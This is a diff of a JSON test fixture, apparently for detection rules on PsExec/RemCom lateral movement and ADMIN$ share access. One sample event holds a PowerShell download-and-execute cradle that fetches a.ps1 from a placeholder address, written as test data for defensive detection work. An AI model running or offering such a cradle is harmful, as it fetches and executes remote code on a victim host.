@@ -1,40 +1,6 @@
 [
-  {
-    "expect_match": true,
-    "events": [
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      },
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      },
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      },
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      }
-    ]
-  },
-  {
-    "expect_match": false,
-    "events": [
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      },
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      },
-      {
-        "EventID": 5140,
-        "ShareName": "ADMIN$"
-      }
-    ]
-  }
+  {"expect_match": true, "event": {"Image": "C:\\Windows\\PSEXESVC.exe", "Hashes": "MD5=00000000000000000000000000000000,SHA256=1409E010675BF4A40DB0A845B60DB3AAE5B302834E80ADEEC884AEBC55ECCBF7"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\PSEXESVC.exe", "Hashes": "SHA256=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"}},
+  {"expect_match": false, "event": {"EventID": 5140, "ShareName": "\\\\*\\ADMIN$", "SubjectUserName": "admin"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "ParentImage": "C:\\Windows\\RemComSvc.exe", "CommandLine": "powershell.exe -c Invoke-Expression (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a.ps1')"}}
 ]
